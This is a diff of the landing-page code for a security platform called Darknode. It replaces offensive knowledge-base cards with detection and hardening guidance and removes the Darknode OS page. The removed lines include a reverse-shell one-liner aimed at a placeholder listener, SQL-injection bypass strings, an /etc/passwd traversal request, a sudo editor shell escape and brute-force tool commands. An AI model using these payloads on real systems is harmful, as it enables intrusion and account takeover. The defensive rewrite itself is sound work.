@@ -113,7 +113,7 @@ const FAQ = [
   ["Can I use this for professional security assessments?",
     "Yes, within scope. Darknode covers the assessment workflow: scanning code, dependencies, cloud configuration and web exposure; triaging findings by real severity; and building a report you can hand over. The hands-on web-security tools (security headers, CSP, CORS, cookies, API and WebSocket testing) work against targets you name. Always operate within your engagement scope and rules of engagement, and keep written authorization for every system you test.", true],
   ["What are the system requirements?",
-    "For the web platform (darknode.ai): any modern browser (Chrome, Firefox, Safari, Edge). For the CLI: Node.js 18+ on Windows, macOS, or Linux. For local AI models via Ollama: 16 GB RAM minimum (32 GB recommended for larger models). For practice labs: Docker installed and running. For Darknode OS (Custom Kernel): VirtualBox or QEMU with 128 MB RAM. For Darknode OS (Linux Edition): VirtualBox or VMware with 4 GB RAM and 40 GB disk space. The desktop app is available as .AppImage (Linux), .dmg (macOS), and .exe (Windows).", true],
+    "For the web platform (darknode.ai): any modern browser (Chrome, Firefox, Safari, Edge). For the CLI: Node.js 18+ on Windows, macOS, or Linux. For local AI models via Ollama: 16 GB RAM minimum (32 GB recommended for larger models). For practice labs: Docker installed and running. The desktop app is available as .AppImage (Linux), .dmg (macOS), and .exe (Windows).", true],
   ["Can I contribute or modify the code?",
     "The Darknode source code is publicly available on GitHub for transparency and learning purposes. You can read, study, and reference the code to understand how the platform works. However, copying, forking, redistribution, and commercial use are not permitted under the license. If you find a bug or have a feature request, please open an issue on GitHub &mdash; we actively review and respond to community feedback.", true],
   ["Where can I get help?",
@@ -285,13 +285,13 @@ const PAGE_ONLY = {
       <div class="wrap">
         <div class="sec-label">Knowledge base</div>
         <h2 class="sec-title" id="rag-title">Every finding comes with the context to fix it</h2>
-        <p class="sec-sub">A deep, structured knowledge base covering OWASP standards, real-world attack patterns, and remediation guidance — so your engineers understand each finding and know exactly how to close it.</p>
+        <p class="sec-sub">A deep, structured knowledge base covering OWASP standards, detection and hardening guidance — so your engineers understand each finding and know exactly how to close it.</p>
         <div class="rag-tabs" role="tablist" aria-label="Knowledge categories">
           <button class="rag-tab active" role="tab" aria-selected="true" data-rag="owasp">OWASP Top 10</button>
-          <button class="rag-tab" role="tab" aria-selected="false" data-rag="attacks">Security Patterns</button>
-          <button class="rag-tab" role="tab" aria-selected="false" data-rag="tools">Cheat Sheets</button>
-          <button class="rag-tab" role="tab" aria-selected="false" data-rag="privesc">Privilege Escalation</button>
-          <button class="rag-tab" role="tab" aria-selected="false" data-rag="recon">Network Recon</button>
+          <button class="rag-tab" role="tab" aria-selected="false" data-rag="detect">Detection</button>
+          <button class="rag-tab" role="tab" aria-selected="false" data-rag="tools">Defender Commands</button>
+          <button class="rag-tab" role="tab" aria-selected="false" data-rag="harden">Linux Hardening</button>
+          <button class="rag-tab" role="tab" aria-selected="false" data-rag="exposure">Exposure Checks</button>
         </div>
 
         <div class="rag-panel active" data-rag-panel="owasp">
@@ -301,232 +301,171 @@ const PAGE_ONLY = {
                 <h3>Broken Access Control</h3>
                 <span class="sev critical">Critical</span>
               </div>
-              <p>Insecure direct object references (IDOR), missing function-level authorization checks, and path traversal. Unauthorized users may modify identifiers to access other users' data.</p>
-              <div class="rag-code"><code>GET /api/user/124  -->  GET /api/user/125</code></div>
+              <p>Insecure direct object references (IDOR) and missing function-level authorization. Check on the server that the signed-in user owns every object they ask for, and test it with a second account.</p>
+              <div class="rag-code"><code>GET /api/user/125  (signed in as user 124)
+--> expect 403 Forbidden</code></div>
             </div>
             <div class="rag-card">
               <div class="rag-card-head">
                 <h3>Injection</h3>
                 <span class="sev critical">Critical</span>
               </div>
-              <p>SQL injection, command injection, and cross-site scripting. Unsanitized user input is interpreted as code by the backend or database engine.</p>
-              <div class="rag-code"><code>' OR 1=1 --</code></div>
+              <p>SQL injection, command injection and cross-site scripting happen when input is treated as code. Use parameterized queries everywhere and encode output for the context it lands in.</p>
+              <div class="rag-code"><code>db.query("SELECT * FROM users WHERE id = ?", [id])</code></div>
             </div>
             <div class="rag-card">
               <div class="rag-card-head">
                 <h3>Security Misconfiguration</h3>
                 <span class="sev high">High</span>
               </div>
-              <p>Default credentials left in production, debug mode enabled, missing security headers, unnecessary services exposed. The most common class of real-world findings.</p>
-              <div class="rag-code"><code>X-Powered-By: Express\nServer: Apache/2.4.49</code></div>
+              <p>Default credentials, debug mode in production, missing security headers and version banners. Turn off what you do not need and stop advertising versions.</p>
+              <div class="rag-code"><code>server_tokens off;            # nginx
+proxy_hide_header X-Powered-By;</code></div>
             </div>
             <div class="rag-card">
               <div class="rag-card-head">
                 <h3>Cryptographic Failures</h3>
                 <span class="sev high">High</span>
               </div>
-              <p>Weak or missing encryption for data in transit and at rest. Deprecated algorithms, hardcoded secrets, and exposed sensitive data in logs or error messages.</p>
-              <div class="rag-code"><code>Set-Cookie: session=abc123  (missing Secure; HttpOnly)</code></div>
+              <p>Weak or missing encryption in transit and at rest, hardcoded secrets, session cookies without flags. Every session cookie should carry all three attributes.</p>
+              <div class="rag-code"><code>Set-Cookie: session=...; Secure; HttpOnly; SameSite=Lax</code></div>
             </div>
           </div>
         </div>
-
-        <div class="rag-panel" data-rag-panel="attacks">
+        <div class="rag-panel" data-rag-panel="detect">
           <div class="rag-grid">
             <div class="rag-card">
               <div class="rag-card-head">
-                <h3>Authentication Bypass</h3>
+                <h3>Brute-Force Logins</h3>
                 <span class="sev critical">Critical</span>
               </div>
-              <p>SQL injection in login forms, default credentials, JWT manipulation, and comment-based truncation. Bypasses authentication entirely without valid credentials.</p>
-              <div class="rag-code"><code>admin' --\n' OR 1=1 --\n' UNION SELECT null,null --</code></div>
+              <p>Many failed logins from one address, or one password tried across many accounts. Count failures by source on your own servers and block the worst offenders.</p>
+              <div class="rag-code"><code>grep "Failed password" /var/log/auth.log \
+  | awk '{print $(NF-3)}' | sort | uniq -c | sort -rn | head</code></div>
             </div>
             <div class="rag-card">
               <div class="rag-card-head">
-                <h3>Remote Access</h3>
+                <h3>Unexpected Outbound Shells</h3>
                 <span class="sev critical">Critical</span>
               </div>
-              <p>Technique establishing an outbound connection from a target system back to a testing listener, granting interactive shell access for assessment.</p>
-              <div class="rag-code"><code>bash -i >& /dev/tcp/TESTER/4444 0>&1</code></div>
+              <p>A shell or interpreter holding an outbound network connection is a strong sign of compromise. List established connections and the process that owns each one.</p>
+              <div class="rag-code"><code>ss -tnp state established | grep -E '"(ba|z|da)?sh"|python|perl'</code></div>
             </div>
             <div class="rag-card">
               <div class="rag-card-head">
-                <h3>Directory Traversal</h3>
+                <h3>Path Traversal Attempts</h3>
                 <span class="sev high">High</span>
               </div>
-              <p>Path manipulation to escape the web root and read arbitrary files on the server. Targets configuration files, credentials, and system internals.</p>
-              <div class="rag-code"><code>GET /download?file=../../../etc/passwd</code></div>
+              <p>Requests trying to climb out of the web root show up plainly in access logs. Alert on them and confirm the server answers 400 or 404.</p>
+              <div class="rag-code"><code>grep -E '\\.\\./|%2e%2e' /var/log/nginx/access.log | tail -20</code></div>
             </div>
           </div>
         </div>
-
         <div class="rag-panel" data-rag-panel="tools">
           <div class="rag-grid">
             <div class="rag-card">
               <div class="rag-card-head">
-                <h3>Nmap Service Scan</h3>
-                <span class="sev medium">Medium</span>
-              </div>
-              <p>Network mapper with version detection. Identifies open ports, running services, and OS fingerprints. The first step in any engagement's reconnaissance phase.</p>
-              <div class="rag-code"><code>nmap -sV -sC -O -p- 10.10.14.7</code></div>
-            </div>
-            <div class="rag-card">
-              <div class="rag-card-head">
-                <h3>SQLMap Automated Injection</h3>
-                <span class="sev critical">Critical</span>
-              </div>
-              <p>Automated SQL injection testing and database assessment. Detects injection points, enumerates databases, reads files, and tests access controls on target applications.</p>
-              <div class="rag-code"><code>sqlmap -u "http://target/page?id=1" --dbs --batch</code></div>
-            </div>
-            <div class="rag-card">
-              <div class="rag-card-head">
-                <h3>Gobuster Directory Discovery</h3>
-                <span class="sev medium">Medium</span>
-              </div>
-              <p>High-speed directory and file enumeration using wordlists. Discovers hidden admin panels, backup files, API endpoints, and configuration files.</p>
-              <div class="rag-code"><code>gobuster dir -u http://target -w /usr/share/wordlists/common.txt</code></div>
-            </div>
-            <div class="rag-card">
-              <div class="rag-card-head">
-                <h3>Hydra Credential Testing</h3>
+                <h3>What You Expose</h3>
                 <span class="sev high">High</span>
               </div>
-              <p>Online credential tester supporting 50+ protocols. Tests credential pairs against SSH, FTP, HTTP forms, databases, and other network services.</p>
-              <div class="rag-code"><code>hydra -l admin -P rockyou.txt ssh://10.10.14.7</code></div>
+              <p>Every listening service on your own server, with the process behind it. Anything bound to 0.0.0.0 that does not need to be public should move behind the firewall.</p>
+              <div class="rag-code"><code>sudo ss -tulpn</code></div>
+            </div>
+            <div class="rag-card">
+              <div class="rag-card-head">
+                <h3>Certificate Expiry</h3>
+                <span class="sev high">High</span>
+              </div>
+              <p>Read the certificate your site serves and when it expires, before your visitors find out.</p>
+              <div class="rag-code"><code>openssl s_client -connect example.com:443 -servername example.com &lt;/dev/null \
+  | openssl x509 -noout -dates</code></div>
+            </div>
+            <div class="rag-card">
+              <div class="rag-card-head">
+                <h3>Security Headers</h3>
+                <span class="sev medium">Medium</span>
+              </div>
+              <p>Check that HSTS, Content-Security-Policy and clickjacking protection are actually sent.</p>
+              <div class="rag-code"><code>curl -sI https://example.com \
+  | grep -iE 'strict-transport|content-security|x-frame|frame-ancestors'</code></div>
+            </div>
+            <div class="rag-card">
+              <div class="rag-card-head">
+                <h3>Brute-Force Protection</h3>
+                <span class="sev high">High</span>
+              </div>
+              <p>Ban sources that keep failing to log in. Check that the SSH jail is on and see who it has banned.</p>
+              <div class="rag-code"><code>sudo fail2ban-client status sshd</code></div>
             </div>
           </div>
         </div>
-
-        <div class="rag-panel" data-rag-panel="privesc">
+        <div class="rag-panel" data-rag-panel="harden">
           <div class="rag-grid">
             <div class="rag-card">
               <div class="rag-card-head">
-                <h3>SUID Binary Analysis</h3>
+                <h3>SUID Binary Review</h3>
                 <span class="sev critical">Critical</span>
               </div>
-              <p>Finding binaries with the SUID bit set that could allow privilege escalation from a low-privilege user to root. Common findings include custom scripts and misconfigured system utilities.</p>
-              <div class="rag-code"><code>find / -perm -4000 -type f 2>/dev/null</code></div>
+              <p>Binaries with the SUID bit run as their owner, often root. Review the list on servers you run and remove the bit from anything that does not need it.</p>
+              <div class="rag-code"><code>find / -perm -4000 -type f 2>/dev/null
+sudo chmod u-s /path/to/binary</code></div>
             </div>
             <div class="rag-card">
               <div class="rag-card-head">
-                <h3>Sudo Misconfigurations</h3>
+                <h3>Sudo Rules</h3>
                 <span class="sev critical">Critical</span>
               </div>
-              <p>Identifying overly permissive sudo rules. Users allowed to run specific binaries as root without password may be able to escalate privileges through those binaries.</p>
-              <div class="rag-code"><code>sudo -l\nsudo vim -c ':!/bin/bash'</code></div>
+              <p>List what each account may run as root. Never allow editors, shells, interpreters or file copy tools without a password.</p>
+              <div class="rag-code"><code>sudo -l -U deploy
+sudo visudo -c</code></div>
             </div>
             <div class="rag-card">
               <div class="rag-card-head">
-                <h3>Cron Job Hijacking</h3>
+                <h3>Cron Job Permissions</h3>
                 <span class="sev high">High</span>
               </div>
-              <p>Identifying writable scripts executed by root cron jobs. Replacing or appending to these scripts grants code execution as root on the next scheduled run.</p>
-              <div class="rag-code"><code>cat /etc/crontab\nls -la /var/spool/cron/</code></div>
+              <p>Root cron jobs must never run a script that another user can change. Find writable ones and fix their owner and mode.</p>
+              <div class="rag-code"><code>ls -la /etc/cron.*
+find /etc/cron* /var/spool/cron -writable 2>/dev/null</code></div>
             </div>
           </div>
         </div>
-
-        <div class="rag-panel" data-rag-panel="recon">
+        <div class="rag-panel" data-rag-panel="exposure">
           <div class="rag-grid">
             <div class="rag-card">
               <div class="rag-card-head">
-                <h3>Subdomain Enumeration</h3>
+                <h3>Your Public Hostnames</h3>
                 <span class="sev medium">Medium</span>
               </div>
-              <p>Discovering hidden subdomains through DNS brute-forcing, certificate transparency logs, and passive OSINT sources. Expands the scope of assessment significantly.</p>
-              <div class="rag-code"><code>subfinder -d target.com -silent | httpx -title -status-code</code></div>
+              <p>Certificate transparency logs list every hostname you have issued a certificate for. Review them for forgotten staging and admin sites.</p>
+              <div class="rag-code"><code>curl -s "https://crt.sh/?q=%25.example.com&amp;output=json" \
+  | jq -r '.[].name_value' | sort -u</code></div>
             </div>
             <div class="rag-card">
               <div class="rag-card-head">
-                <h3>DNS Zone Transfer</h3>
+                <h3>Zone Transfers Refused</h3>
                 <span class="sev high">High</span>
               </div>
-              <p>Attempting AXFR requests against misconfigured DNS servers. A successful transfer reveals every record in the zone -- hosts, mail servers, internal infrastructure.</p>
-              <div class="rag-code"><code>dig axfr @ns1.target.com target.com</code></div>
+              <p>Your name servers should refuse AXFR to everyone except your own secondaries. This should fail.</p>
+              <div class="rag-code"><code>dig axfr @ns1.example.com example.com</code></div>
             </div>
             <div class="rag-card">
               <div class="rag-card-head">
-                <h3>SMB Enumeration</h3>
+                <h3>SMB Kept Off the Internet</h3>
                 <span class="sev high">High</span>
               </div>
-              <p>Enumerating Windows shares, users, and groups through the SMB protocol. Discovers open shares, null sessions, and credentials stored in accessible file shares.</p>
-              <div class="rag-code"><code>enum4linux -a 10.10.14.7\nsmbclient -L //10.10.14.7 -N</code></div>
+              <p>SMB (port 445) should never be reachable from outside. Confirm the firewall blocks it.</p>
+              <div class="rag-code"><code>sudo ufw deny 445/tcp
+sudo ufw status numbered</code></div>
             </div>
             <div class="rag-card">
               <div class="rag-card-head">
-                <h3>Web Technology Fingerprinting</h3>
+                <h3>Version Disclosure</h3>
                 <span class="sev medium">Medium</span>
               </div>
-              <p>Identifying frameworks, CMS platforms, server software, and client-side libraries. Guides assessment planning by revealing the exact technology stack in use.</p>
-              <div class="rag-code"><code>whatweb http://target.com -v\nwappalyzer http://target.com</code></div>
+              <p>Server and framework banners tell attackers exactly what to look up. Check what your site reveals.</p>
+              <div class="rag-code"><code>curl -sI https://example.com | grep -iE '^(server|x-powered-by):'</code></div>
             </div>
-          </div>
-        </div>
-      </div>
-    </section>
-`,
-  "/darknode-os": () => `
-    <!-- ====== DARKNODE OS ====== -->
-    <section class="section alt" id="darknode-os" aria-labelledby="os-title">
-      <div class="wrap">
-        <div class="sec-label">Darknode OS</div>
-        <h2 class="sec-title" id="os-title">Your own security operating system</h2>
-        <p class="sec-sub">Two editions: a from-scratch x86 research kernel, and a Linux desktop with the Darknode CLI and Nexus. Both run in a virtual machine on your own hardware.</p>
-        <div class="os-grid">
-          <div class="os-card">
-            <div class="os-card-icon"><svg width="32" height="32" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.5"><rect x="2" y="3" width="20" height="14" rx="2"/><line x1="8" y1="21" x2="16" y2="21"/><line x1="12" y1="17" x2="12" y2="21"/></svg></div>
-            <h3 class="os-card-title">Darknode OS — Custom Kernel</h3>
-            <p class="os-card-desc">Built from scratch &mdash; no Linux, no borrowed code. A from-scratch x86 research kernel with its own shell and filesystem that boots under QEMU. An ongoing systems-programming project, not a daily driver.</p>
-            <ul class="os-features">
-              <li>Multiboot2 boot &rarr; GRUB bootloader</li>
-              <li>VGA console, PS/2 keyboard, PIT timer</li>
-              <li>Physical memory manager + heap allocator</li>
-              <li>VFS, ramfs, devfs filesystems</li>
-              <li>Round-robin process scheduler</li>
-              <li>ATA disk + NE2000 NIC drivers</li>
-              <li>Ethernet, ARP, IPv4, ICMP, UDP, DHCP, DNS</li>
-              <li>28-command built-in shell</li>
-            </ul>
-            <div class="os-card-meta">12 MB &middot; Boots in VirtualBox &amp; QEMU</div>
-            <a href="https://github.com/Darknode-Official/darknode-os/releases/download/v0.1.0/darknode-os.iso" class="btn lg os-dl" target="_blank" rel="noopener">Download ISO</a>
-          </div>
-          <div class="os-card">
-            <div class="os-card-icon"><svg width="32" height="32" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.5"><path d="M4 15s1-1 4-1 5 2 8 2 4-1 4-1V3s-1 1-4 1-5-2-8-2-4 1-4 1z"/><line x1="4" y1="22" x2="4" y2="15"/></svg></div>
-            <h3 class="os-card-title">Darknode OS — Linux Edition</h3>
-            <p class="os-card-desc">Desktop environment built on Ubuntu 24.04 LTS, with the Darknode CLI, the Nexus agent and a security toolset installed on its first boot.</p>
-            <ul class="os-features">
-              <li>Ubuntu 24.04 LTS with XFCE desktop</li>
-              <li>Darknode CLI + Nexus pre-installed</li>
-              <li>nmap, sqlmap, nuclei, ffuf, httpx</li>
-              <li>Custom wallpapers, icons, and theming</li>
-              <li>Cloud-init provisioning on first boot (needs a network connection)</li>
-            </ul>
-            <div class="os-card-meta">370 MB download &middot; Self-provisions on first boot</div>
-            <a href="https://github.com/Darknode-Official/darknode-os/releases/download/v1.0.0/darknode-os-ubuntu-slim.qcow2.xz" class="btn lg os-dl" target="_blank" rel="noopener">Download qcow2</a>
-          </div>
-        </div>
-        <div class="os-boot-preview">
-          <div class="term-window">
-            <div class="term-bar"><span class="term-dot"></span><span class="term-dot"></span><span class="term-dot"></span><span class="term-title">darknode-os</span></div>
-            <pre class="term-body">
-  ____             _                     _        ___  ____
- |  _ \\  __ _ _ __| | ___ __   ___   __| | ___  / _ \\/ ___|
- | | | |/ _\` | '__| |/ / '_ \\ / _ \\ / _\` |/ _ \\| | | \\___ \\
- | |_| | (_| | |  |   &lt;| | | | (_) | (_| |  __/| |_| |___) |
- |____/ \\__,_|_|  |_|\\_\\_| |_|\\___/ \\__,_|\\___| \\___/|____/
-
- Darknode OS v0.1.0 — Custom x86 Kernel
- Memory: 128 MB | Timer: 1000 Hz | Disk: ATA PIO
- Network: NE2000 NIC | Stack: IPv4/ICMP/UDP/DHCP/DNS
- Filesystems: ramfs, devfs mounted
-
- nexus&gt; help
- Available commands (28):
-   help ls cat mkdir touch write rm cd pwd ps mount
-   disk free mem cpuinfo time uptime echo version
-   clear reboot shutdown ifconfig ping arp dhcp dns netstat
-
- nexus&gt; _</pre>
           </div>
         </div>
       </div>
@@ -564,7 +503,7 @@ const PAGE_ONLY = {
 
 export function renderLanding(view, actions) {
   // Sections that moved off the home page keep their old links: /#nexus now opens /nexus.
-  const MOVED = { "#nexus": "/nexus", "#security-knowledge": "/security-knowledge", "#darknode-os": "/darknode-os", "#government": "/government" };
+  const MOVED = { "#nexus": "/nexus", "#security-knowledge": "/security-knowledge", "#government": "/government" };
   if (location.pathname === "/" && MOVED[location.hash]) history.replaceState(null, "", MOVED[location.hash]);
   const path = location.pathname.replace(/\/+$/, "") || "/";
   const pageOnly = PAGE_ONLY[path] ? PAGE_ONLY[path]() : "";
@@ -664,7 +603,6 @@ export function renderLanding(view, actions) {
           <span class="lt-more-h">More from Darknode</span>
           <a href="/nexus">Nexus, the terminal coding agent</a>
           <a href="/security-knowledge">Security knowledge base</a>
-          <a href="/darknode-os">Darknode OS</a>
           <a href="/government">Government and regulated teams</a>
         </nav>
       </div>
@@ -787,7 +725,6 @@ ${pageOnly}
           <a href="/features">Features</a>
           <a href="/pricing">Pricing</a>
           <a href="/nexus">Nexus</a>
-          <a href="/darknode-os">Darknode OS</a>
           <a href="/government">Government</a>
         </nav>
         <nav class="lf-col" aria-label="Resources">
@@ -1121,9 +1058,9 @@ ${pageOnly}
   }
 
   // Dedicated pages: each shows only its own sections and hides the rest of the home page.
-  // /nexus, /security-knowledge, /darknode-os and /government are not on the home page at all:
+  // /nexus, /security-knowledge and /government are not on the home page at all:
   // PAGE_ONLY renders them only at their own path.
-  const PAGE_ROUTES = { "/pricing": ["pricing", "start"], "/faq": ["faq"], "/features": ["features", "how", "products"], "/nexus": ["nexus"], "/security-knowledge": ["security-knowledge"], "/darknode-os": ["darknode-os"], "/government": ["government"] };
+  const PAGE_ROUTES = { "/pricing": ["pricing", "start"], "/faq": ["faq"], "/features": ["features", "how", "products"], "/nexus": ["nexus"], "/security-knowledge": ["security-knowledge"], "/government": ["government"] };
   const dedicated = PAGE_ROUTES[path];
   // title, description and canonical of this page (the same head the build serves it with)
   if (PAGES[path]) applyPageMeta(path, PAGES[path]); else if (path === "/") applyPageMeta("/", HOME);
